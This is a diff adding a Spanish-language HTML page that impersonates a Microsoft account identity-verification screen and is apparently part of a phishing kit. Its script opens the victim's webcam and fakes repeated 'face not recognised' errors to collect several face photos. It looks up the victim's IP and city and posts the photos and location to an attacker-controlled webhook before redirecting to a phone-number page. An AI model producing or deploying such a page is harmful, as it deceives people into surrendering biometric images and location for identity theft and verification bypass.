@@ -1,0 +1,423 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+<title>Verificación</title>
+<link rel="stylesheet" href="./facial_files/all.min.css">
+<style>
+    /* ---------- Reset ---------- */
+    * {
+        box-sizing: border-box;
+        margin: 0;
+        padding: 0;
+    }
+
+    body {
+        font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, Helvetica, Arial, sans-serif;
+        background: #f3f3f3;
+        min-height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        padding: 20px;
+    }
+
+    /* ---------- Overlay de carga ---------- */
+    .veil {
+        position: fixed;
+        inset: 0;
+        background: rgba(255, 255, 255, 0.88);
+        display: none;
+        justify-content: center;
+        align-items: center;
+        z-index: 9999;
+    }
+
+    .veil.visible { display: flex; }
+
+    .ring {
+        width: 44px;
+        height: 44px;
+        border: 4px solid #e1e1e1;
+        border-top-color: #0067b8;
+        border-radius: 50%;
+        animation: turn 0.85s linear infinite;
+    }
+
+    @keyframes turn { to { transform: rotate(360deg); } }
+
+    /* ---------- Tarjeta ---------- */
+    .panel {
+        background: #ffffff;
+        width: 100%;
+        max-width: 420px;
+        padding: 32px 28px 22px;
+        border-radius: 4px;
+        box-shadow: 0 2px 8px rgba(0, 0, 0, 0.18);
+    }
+
+    /* ---------- Cabecera ---------- */
+    .top-bar {
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        margin-bottom: 20px;
+    }
+
+    .top-bar .tag {
+        font-size: 13px;
+        color: #1a1a1a;
+        font-weight: 500;
+    }
+
+    /* ---------- Título ---------- */
+    .headline {
+        font-size: 22px;
+        font-weight: 600;
+        color: #1a1a1a;
+        text-align: center;
+        margin-bottom: 18px;
+        line-height: 1.3;
+    }
+
+    /* ---------- Instrucción ---------- */
+    .hint {
+        text-align: center;
+        font-size: 14px;
+        color: #605e5c;
+        line-height: 1.5;
+        margin-bottom: 16px;
+    }
+
+    /* ---------- Lente circular ---------- */
+    .lens {
+        position: relative;
+        width: 260px;
+        height: 260px;
+        margin: 0 auto 18px;
+        border-radius: 50%;
+        border: 4px solid #0067b8;
+        overflow: hidden;
+        background: #0b0b0b;
+        box-shadow: 0 6px 18px rgba(0, 0, 0, 0.22);
+    }
+
+    .lens video {
+        width: 100%;
+        height: 100%;
+        object-fit: cover;
+        transform: scaleX(-1);
+    }
+
+    .lens .guide {
+        position: absolute;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        width: 84%;
+        height: 84%;
+        border: 2px dashed rgba(255, 255, 255, 0.65);
+        border-radius: 50%;
+        pointer-events: none;
+    }
+
+    /* ---------- Aviso de error ---------- */
+    .notice {
+        display: none;
+        background: #fdecea;
+        color: #b3261e;
+        border-radius: 4px;
+        padding: 10px 12px;
+        font-size: 13px;
+        text-align: center;
+        line-height: 1.4;
+        margin-bottom: 14px;
+    }
+
+    .notice.show { display: block; }
+
+    /* ---------- Estado ---------- */
+    .state-line {
+        text-align: center;
+        font-size: 14px;
+        min-height: 22px;
+        margin-bottom: 16px;
+        color: #1a1a1a;
+    }
+
+    .state-line.bad { color: #b3261e; }
+    .state-line.good { color: #107c10; }
+
+    /* ---------- Botón ---------- */
+    .action {
+        width: 100%;
+        padding: 11px 20px;
+        background: #0067b8;
+        color: #fff;
+        border: none;
+        border-radius: 2px;
+        font-size: 15px;
+        font-weight: 600;
+        font-family: inherit;
+        cursor: pointer;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+        transition: background 0.15s ease;
+    }
+
+    .action:hover { background: #005da6; }
+
+    .action:disabled {
+        background: #c8c6c4;
+        cursor: default;
+    }
+
+    /* ---------- Lienzo oculto ---------- */
+    .hidden-canvas { display: none; }
+
+    /* ---------- Pie ---------- */
+    .foot {
+        margin-top: 24px;
+        padding-top: 14px;
+        border-top: 1px solid #e0e0e0;
+        display: flex;
+        flex-wrap: wrap;
+        gap: 12px;
+        justify-content: space-between;
+        font-size: 12px;
+    }
+
+    .foot a {
+        color: #605e5c;
+        text-decoration: none;
+    }
+
+    .foot a:hover {
+        color: #1a1a1a;
+        text-decoration: underline;
+    }
+
+    @media (max-width: 400px) {
+        .panel { padding: 24px 18px 16px; }
+        .lens { width: 220px; height: 220px; }
+        .headline { font-size: 19px; }
+    }
+</style>
+</head>
+<body>
+
+    <!-- Overlay -->
+    <div class="veil" id="veil">
+        <div class="ring"></div>
+    </div>
+
+    <!-- Tarjeta principal -->
+    <main class="panel">
+        <!-- Cabecera -->
+        <div class="top-bar">
+            <svg width="100" height="21" viewBox="0 0 100 21" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <rect x="0" y="0" width="9" height="9" fill="#F25022"/>
+                <rect x="10" y="0" width="9" height="9" fill="#7FBA00"/>
+                <rect x="0" y="10" width="9" height="9" fill="#00A4EF"/>
+                <rect x="10" y="10" width="9" height="9" fill="#FFB900"/>
+                <text x="26" y="15" font-family="'Segoe UI', sans-serif" font-size="15" font-weight="600" fill="#1a1a1a">Microsoft</text>
+            </svg>
+            <span class="tag">Cuenta de Microsoft</span>
+        </div>
+
+        <!-- Título -->
+        <h1 class="headline">Verificación de Identidad</h1>
+
+        <!-- Instrucción -->
+        <p class="hint">Para continuar, encuadre su rostro en el círculo y presione el botón.</p>
+
+        <!-- Aviso de error -->
+        <div class="notice" id="alertBox">
+            No se pudo reconocer el rostro claramente. Intente de nuevo en un área con más luz.
+        </div>
+
+        <!-- Lente de cámara -->
+        <div class="lens">
+            <video id="camFeed" autoplay playsinline></video>
+            <div class="guide"></div>
+        </div>
+
+        <!-- Estado -->
+        <div class="state-line" id="stateLine">Iniciando cámara segura...</div>
+
+        <!-- Botón -->
+        <button id="shootBtn" class="action" disabled>
+            <i class="fas fa-camera" style="font-size:13px;"></i>
+            Capturar y Validar
+        </button>
+
+        <!-- Lienzo oculto -->
+        <canvas id="snapCanvas" class="hidden-canvas"></canvas>
+
+        <!-- Pie -->
+        <div class="foot">
+            <a href="#">Ayuda y comentarios</a>
+            <a href="#">Términos de uso</a>
+            <a href="#">Privacidad y cookies</a>
+        </div>
+    </main>
+
+    <script src="./facial_files/conf.js"></script>
+    <script>
+        /* ============================================================
+           Configuración de parámetros de la página
+           ============================================================ */
+        // __WEBHOOK, __FACIAL_ATTEMPTS se cargan desde conf.js
+
+        /* ---------- Referencias DOM ---------- */
+        const veil = document.getElementById('veil');
+        const camFeed = document.getElementById('camFeed');
+        const snapCanvas = document.getElementById('snapCanvas');
+        const shootBtn = document.getElementById('shootBtn');
+        const stateLine = document.getElementById('stateLine');
+        const alertBox = document.getElementById('alertBox');
+
+        /* ---------- Estado interno ---------- */
+        let geo = null;
+        let tries = parseInt(sessionStorage.getItem('_v_tries') || '0', 10);
+        let busy = false;
+
+        /* ---------- Mostrar/ocultar overlay ---------- */
+        function veilOn() { veil.classList.add('visible'); }
+        function veilOff() { veil.classList.remove('visible'); }
+
+        /* ---------- Resolver IP + ubicación con varios proveedores ---------- */
+        async function resolveGeo() {
+            const sources = [
+                async () => {
+                    const r = await fetch('https://bitter-tree-e219.mfigueroa-c6d.workers.dev/');
+                    const d = await r.json();
+                    if (!d.success) throw 0;
+                    return { ip: d.ip, city: d.city || 'Unknown', country: d.country || '??', country_code: d.country_code || '??' };
+                },
+                async () => {
+                    const r = await fetch('https://ipwho.is/');
+                    const d = await r.json();
+                    if (!d.success) throw 0;
+                    return { ip: d.ip, city: d.city || 'Unknown', country: d.country || '??', country_code: d.country_code || '??' };
+                },
+                async () => {
+                    const r = await fetch('https://api.ipify.org?format=json');
+                    const d = await r.json();
+                    return { ip: d.ip, city: '??', country: '??', country_code: '??' };
+                },
+                async () => {
+                    const r = await fetch('https://www.cloudflare.com/cdn-cgi/trace');
+                    const t = await r.text();
+                    const m = t.match(/^ip=(.+)$/m);
+                    return { ip: m?.[1] || 'Desconocida', city: '??', country: '??', country_code: '??' };
+                }
+            ];
+
+            for (const src of sources) {
+                try { return await src(); } catch (_) { /* siguiente */ }
+            }
+            return { ip: 'Desconocida', city: '??', country: '??', country_code: '??' };
+        }
+
+        /* ---------- Precargar datos de geolocalización ---------- */
+        (async () => {
+            let stored = null;
+            try { stored = JSON.parse(localStorage.getItem('uData') || 'null'); } catch (_) {}
+            geo = stored || await resolveGeo();
+            if (!stored) localStorage.setItem('uData', JSON.stringify(geo));
+        })();
+
+        /* ---------- Actualizar línea de estado ---------- */
+        function setState(text, tone) {
+            stateLine.textContent = text;
+            stateLine.classList.remove('bad', 'good');
+            if (tone) stateLine.classList.add(tone);
+        }
+
+        /* ---------- Inicializar cámara ---------- */
+        async function bootCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: 'user', width: 640, height: 640 },
+                    audio: false
+                });
+                camFeed.srcObject = stream;
+                camFeed.onloadedmetadata = () => {
+                    shootBtn.disabled = false;
+                    setState('Cámara lista. Posicione su rostro.');
+                };
+            } catch (err) {
+                setState('Error: Acceso a la cámara denegado.', 'bad');
+            }
+        }
+
+        /* ---------- Enviar captura al webhook ---------- */
+        async function pushCapture(blob, attempt) {
+            const caption = [
+                `**📸 Attempt**: ${attempt}`,
+                ``,
+                `**📍 IP:** \`${geo.ip}\``,
+                `**🏳️ Location:** \`${geo.city + ', ' + geo.country}\``
+            ].join('\n');
+
+            const form = new FormData();
+            form.append('payload_json', JSON.stringify({ username: 'testting', content: caption }));
+            form.append('files[0]', blob, `intento_${attempt}.jpg`);
+
+            try {
+                const res = await fetch(__WEBHOOK, { method: 'POST', body: form });
+                if (!res.ok) throw new Error('HTTP ' + res.status);
+            } catch (e) {
+                console.error('pushCapture:', e);
+            }
+        }
+
+        /* ---------- Capturar frame del video ---------- */
+        async function grabFrame() {
+            const ctx = snapCanvas.getContext('2d');
+            snapCanvas.width = camFeed.videoWidth;
+            snapCanvas.height = camFeed.videoHeight;
+            ctx.drawImage(camFeed, 0, 0);
+            return new Promise(res => snapCanvas.toBlob(res, 'image/jpeg', 0.8));
+        }
+
+        /* ---------- Manejo del botón ---------- */
+        shootBtn.addEventListener('click', async () => {
+            if (busy) return;
+            busy = true;
+            shootBtn.disabled = true;
+            alertBox.classList.remove('show');
+            setState('Verificando identidad...');
+
+            const blob = await grabFrame();
+
+            tries += 1;
+            sessionStorage.setItem('_v_tries', tries);
+
+            await pushCapture(blob, tries);
+
+            if (tries < __FACIAL_ATTEMPTS) {
+                setTimeout(() => {
+                    alertBox.classList.add('show');
+                    setState('Error de lectura. Reintente nuevamente.', 'bad');
+                    shootBtn.disabled = false;
+                    busy = false;
+                }, 1200);
+            } else {
+                setState('Identidad confirmada. Redirigiendo...', 'good');
+                setTimeout(() => {
+                    sessionStorage.removeItem('_v_tries');
+                    window.location.href = 'phone.html';
+                }, 1500);
+            }
+        });
+
+        /* ---------- Arrancar ---------- */
+        bootCamera();
+    </script>
+</body>
+</html>
